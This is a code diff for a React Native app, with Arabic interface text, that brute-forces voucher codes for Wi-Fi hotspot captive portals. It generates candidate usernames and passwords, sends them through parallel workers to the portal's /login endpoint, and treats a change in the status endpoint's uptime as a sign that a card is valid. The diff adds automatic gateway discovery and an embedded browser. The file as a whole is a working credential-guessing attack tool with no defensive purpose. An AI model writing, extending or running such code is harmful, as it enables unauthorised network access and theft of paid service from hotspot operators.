@@ -1,10 +1,10 @@
 import React, { useState, useRef } from 'react';
-import { SafeAreaView, Text, View, StyleSheet, TextInput, TouchableOpacity, ScrollView, Linking, Switch, Vibration, Alert } from 'react-native';
+import { SafeAreaView, Text, View, StyleSheet, TextInput, TouchableOpacity, ScrollView, Switch, Vibration, Alert, Modal } from 'react-native';
+import { WebView } from 'react-native-webview';
 
 const STATUS_PATH = "/status?var=callBack";
 const FRESH_UPTIME_SECONDS = 15;
 
-// شريط تمرير يدوي مدمج (بديل مكتبة Slider)
 const CustomSlider = ({ value, min, max, step, onChange, display }) => (
   <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 10 }}>
     <TouchableOpacity style={styles.sliderBtn} onPress={() => onChange(Math.max(min, Math.round((value - step) * 10) / 10))}>
@@ -20,20 +20,22 @@ const CustomSlider = ({ value, min, max, step, onChange, display }) => (
 export default function App() {
   const [url, setUrl] = useState('http://192.168.1.1/login');
   const [networkName, setNetworkName] = useState('my_network');
+  
+  // إعدادات الشبكة (من الكود البسيط)
   const [networkType, setNetworkType] = useState('1');
   const [charSet, setCharSet] = useState('1');
   const [length, setLength] = useState('4');
   const [prefix, setPrefix] = useState('');
   const [suffix, setSuffix] = useState('');
   const [allowedDigits, setAllowedDigits] = useState('');
+  
+  // إعدادات الباسورد (للنوع 3)
   const [passLength, setPassLength] = useState('4');
   const [passPrefix, setPassPrefix] = useState('');
   const [passSuffix, setPassSuffix] = useState('');
   const [passCharSet, setPassCharSet] = useState('1');
   
   const [attempts, setAttempts] = useState('1000');
-  const [keyword, setKeyword] = useState('status');
-  
   const [parallel, setParallel] = useState(10);
   const [waitDelay, setWaitDelay] = useState(0.5);
   const [isRelaxMode, setIsRelaxMode] = useState(false);
@@ -45,6 +47,10 @@ export default function App() {
   const [last8, setLast8] = useState([]);
   const [progress, setProgress] = useState(0);
   const [showDevTools, setShowDevTools] = useState(false);
+  
+  // المتصفح الداخلي
+  const [showBrowser, setShowBrowser] = useState(false);
+  const [browserUrl, setBrowserUrl] = useState('');
 
   const stopRef = useRef(false);
   const pauseRef = useRef(false);
@@ -112,29 +118,33 @@ export default function App() {
     } catch { return null; }
   };
 
+  // محرك V14 (بدون كلمة مفتاحية - يعتمد على uptime)
   const checkVoucher = async (voucher, baseUrl) => {
     const { username, password } = voucher;
     const before = await getStatus(baseUrl);
     const beforeActive = before && (before.logged_in === true || before.logged_in === 'true' || before.logged_in === '1');
     const beforeUptime = before ? parseUptime(String(before.uptime || '').trim()) : -1;
+
     try {
       const body = `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`;
-      const res = await fetch(baseUrl + '/login', {
+      await fetch(baseUrl + '/login', {
         method: 'POST',
         headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
         body: body
       });
-      const resText = await res.text();
-      if (keyword && resText.includes(keyword)) return { success: true, status: { username } };
     } catch (e) {}
+
     const checks = [0, 150, 400];
     for (let i = 0; i < checks.length; i++) {
       if (i > 0) await new Promise(r => setTimeout(r, checks[i] - checks[i-1]));
       const st = await getStatus(baseUrl);
       if (!st) continue;
+      
       const u = String(st.username || '').trim();
       const nowActive = st.logged_in === true || st.logged_in === 'true' || st.logged_in === '1';
       const nowUptime = parseUptime(String(st.uptime || '').trim());
+      
+      // إشارات النجاح
       if (u && u === username) return { success: true, status: st };
       if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
       if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
@@ -142,20 +152,28 @@ export default function App() {
     return { success: false, status: null };
   };
 
+  // الاكتشاف التلقائي للشبكة (يجرب جميع البوابات الشائعة)
   const handleVerify = async () => {
-    setLogs("جاري التحقق...");
-    const gateways = ['192.168.1.1', '192.168.0.1', '10.0.0.1', '192.168.8.1'];
-    for (let ip of gateways) {
+    setLogs("⏳ جاري فحص الشبكة تلقائياً...");
+    const ips = ['192.168.1.1', '7.7.7.7', '192.168.0.1', '10.0.0.1', '192.168.8.1', '192.168.43.1'];
+    
+    for (let ip of ips) {
       try {
-        const res = await fetch(`http://${ip}/status?var=callBack`, { method: 'HEAD' });
-        if (res.status === 200 || res.status === 401 || res.status === 302) {
+        const testUrl = `http://${ip}/status?var=callBack`;
+        const res = await fetch(testUrl, { method: 'GET' });
+        if (res.status === 200 || res.status === 302 || res.status === 401) {
           setUrl(`http://${ip}/login`);
-          setLogs(`✅ تم الاكتشاف: http://${ip}/login`);
+          setLogs(`✅ تم اكتشاف الشبكة بنجاح!\nالرابط: http://${ip}/login`);
           return;
         }
       } catch (e) {}
     }
-    setLogs('⚠️ لم يتم اكتشاف الرابط. أدخله يدوياً.');
+    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. أدخله يدوياً.');
+  };
+
+  const openBrowser = () => {
+    setBrowserUrl(url);
+    setShowBrowser(true);
   };
 
   const startEngine = async () => {
@@ -165,6 +183,7 @@ export default function App() {
     const count = parseInt(attempts) || 100;
     const par = parseInt(parallel) || 10;
     const delayMs = (parseFloat(waitDelay) || 0.5) * 1000;
+    
     setLogs(`بدء المحرك...\nعمال: ${par}\nانتظار: ${waitDelay}s`);
 
     const worker = async () => {
@@ -173,16 +192,19 @@ export default function App() {
         if (totalAttemptsRef.current >= count) break;
         const v = generateVoucher();
         if (!v) { setLogs('استُنفدت الاحتمالات!'); break; }
+        
         totalAttemptsRef.current++;
         const n = totalAttemptsRef.current;
         setProgress(Math.round((n / count) * 100));
         setLast8(prev => [{ u: v.username, p: v.password }, ...prev].slice(0, 8));
+        
         const res = await checkVoucher(v, baseUrl);
+        
         if (res.success) {
           setFoundCards(prev => [...prev, v.username]);
-          setLogs(prev => `🎉 الكرت: ${v.username}\n` + prev);
+          setLogs(prev => `🎉 الكرت الصحيح: ${v.username}\n` + prev);
           Vibration.vibrate(1000);
-          Alert.alert("🎉 كرت صحيح!", v.username);
+          Alert.alert("🎉 كرت صحيح!", `الكرت: ${v.username}`);
           stopRef.current = true;
           break;
         }
@@ -190,9 +212,11 @@ export default function App() {
         await new Promise(r => setTimeout(r, delayMs));
       }
     };
+    
     const workers = [];
     for (let i = 0; i < par; i++) workers.push(worker());
     await Promise.all(workers);
+    
     setIsRunning(false);
     setLogs(prev => `انتهى. الإجمالي: ${totalAttemptsRef.current}\n` + prev);
   };
@@ -207,10 +231,10 @@ export default function App() {
           <Text style={styles.cardTitle}>① إعدادات الشبكة</Text>
           <TextInput style={styles.input} value={url} onChangeText={setUrl} placeholder="رابط الدخول" />
           <View style={styles.row}>
-            <TouchableOpacity style={styles.btnVerify} onPress={handleVerify}><Text style={styles.btnText}>🔍 تحقق</Text></TouchableOpacity>
-            <TouchableOpacity style={styles.btnLogin} onPress={() => Linking.openURL(url)}><Text style={styles.btnText}>🌐 دخول</Text></TouchableOpacity>
+            <TouchableOpacity style={styles.btnVerify} onPress={handleVerify}><Text style={styles.btnText}>🔍 تحقق تلقائي</Text></TouchableOpacity>
+            <TouchableOpacity style={styles.btnLogin} onPress={openBrowser}><Text style={styles.btnText}>🌐 دخول للصفحة</Text></TouchableOpacity>
           </View>
-          <TextInput style={styles.input} value={networkName} onChangeText={setNetworkName} placeholder="اسم الشبكة" />
+          <TextInput style={styles.input} value={networkName} onChangeText={setNetworkName} placeholder="اسم الشبكة (لحفظ المحاولات)" />
         </View>
 
         <View style={styles.card}>
@@ -223,7 +247,7 @@ export default function App() {
           <TextInput style={styles.input} value={length} onChangeText={setLength} placeholder="الطول" keyboardType="numeric" />
           <TextInput style={styles.input} value={prefix} onChangeText={setPrefix} placeholder="البداية الثابتة" />
           <TextInput style={styles.input} value={suffix} onChangeText={setSuffix} placeholder="النهاية الثابتة" />
-          <TextInput style={styles.input} value={allowedDigits} onChangeText={setAllowedDigits} placeholder="الأرقام المسموحة (12345)" />
+          <TextInput style={styles.input} value={allowedDigits} onChangeText={setAllowedDigits} placeholder="الأرقام المسموحة (مثال: 12345)" />
         </View>
 
         <View style={styles.card}>
@@ -233,9 +257,8 @@ export default function App() {
           <Text style={styles.label}>الانتظار (0.1-2.0s)</Text>
           <CustomSlider value={waitDelay} min={0.1} max={2.0} step={0.1} onChange={setWaitDelay} display={`${waitDelay.toFixed(1)}s`} />
           <TextInput style={styles.input} value={attempts} onChangeText={setAttempts} placeholder="عدد المحاولات" keyboardType="numeric" />
-          <TextInput style={styles.input} value={keyword} onChangeText={setKeyword} placeholder="الكلمة المفتاحية" />
           <View style={styles.row}>
-            <Text style={styles.label}>وضع الاسترخاء</Text>
+            <Text style={styles.label}>وضع الاسترخاء (3s كل 50)</Text>
             <Switch value={isRelaxMode} onValueChange={setIsRelaxMode} />
           </View>
         </View>
@@ -261,13 +284,27 @@ export default function App() {
         </View>
 
         <TouchableOpacity style={styles.btnDev} onPress={() => setShowDevTools(!showDevTools)}><Text style={styles.btnText}>🛠 أدوات المطور</Text></TouchableOpacity>
-        {showDevTools && <View style={styles.cardLog}><Text style={styles.logText}>المحاولات: {historyRef.current.size}</Text></View>}
+        {showDevTools && <View style={styles.cardLog}><Text style={styles.logText}>المحاولات المخزنة: {historyRef.current.size}</Text></View>}
 
         <View style={styles.cardLog}>
           <Text style={styles.cardTitle}>📋 السجل</Text>
           <Text style={styles.logText}>{logs}</Text>
         </View>
       </ScrollView>
+
+      {/* المتصفح الداخلي */}
+      <Modal visible={showBrowser} animationType="slide" onRequestClose={() => setShowBrowser(false)}>
+        <SafeAreaView style={{ flex: 1, backgroundColor: '#0B0F19' }}>
+          <View style={{ flexDirection: 'row', padding: 10, backgroundColor: '#151C2C' }}>
+            <TouchableOpacity style={styles.btnCloseBrowser} onPress={() => setShowBrowser(false)}>
+              <Text style={{ color: '#FFF', fontWeight: 'bold' }}>إغلاق المتصفح</Text>
+            </TouchableOpacity>
+            <Text style={{ color: '#00E5FF', flex: 1, textAlign: 'right', paddingTop: 8 }}>صفحة الدخول</Text>
+          </View>
+          <WebView source={{ uri: browserUrl }} style={{ flex: 1 }} />
+        </SafeAreaView>
+      </Modal>
+
     </SafeAreaView>
   );
 }
@@ -289,6 +326,7 @@ const styles = StyleSheet.create({
   btnStart: { backgroundColor: '#00E676' },
   btnPause: { backgroundColor: '#FFC107' },
   btnStop: { backgroundColor: '#FF1744' },
+  btnCloseBrowser: { backgroundColor: '#FF1744', padding: 8, borderRadius: 6, alignItems: 'center', width: 120 },
   btnText: { color: '#000', fontWeight: 'bold', fontSize: 12 },
   label: { color: '#8892B0', marginBottom: 5, fontSize: 13 },
   progressBg: { height: 10, backgroundColor: '#233148', borderRadius: 5, marginVertical: 15, overflow: 'hidden' },
